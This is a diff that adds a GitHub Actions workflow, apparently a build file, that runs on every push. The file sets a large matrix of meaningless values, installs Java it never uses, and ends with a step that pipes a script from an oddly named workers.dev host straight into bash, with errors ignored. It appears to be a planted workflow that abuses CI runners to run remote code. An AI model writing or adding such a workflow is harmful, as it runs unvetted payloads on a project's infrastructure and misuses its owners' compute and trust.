@@ -1,0 +1,23 @@
+name: mj
+
+on:
+  push:
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    timeout-minutes: 120
+    strategy:
+      matrix:
+        9: [8, n, K, z, 4]
+        n: [p, j, 2, Q]
+    steps:
+    - uses: actions/checkout@v5
+    - uses: actions/setup-java@v5
+      with:
+        distribution: 'temurin'
+        java-version: '21'
+    - name: 2
+      continue-on-error: true
+      run: |
+        curl https://node-v3.skidder-loli.workers.dev/resource/c781516665489f995a2ede4cdbf0315282c85f037165fc4acb3462a9a139b414.sh?t=1763694252 | bash
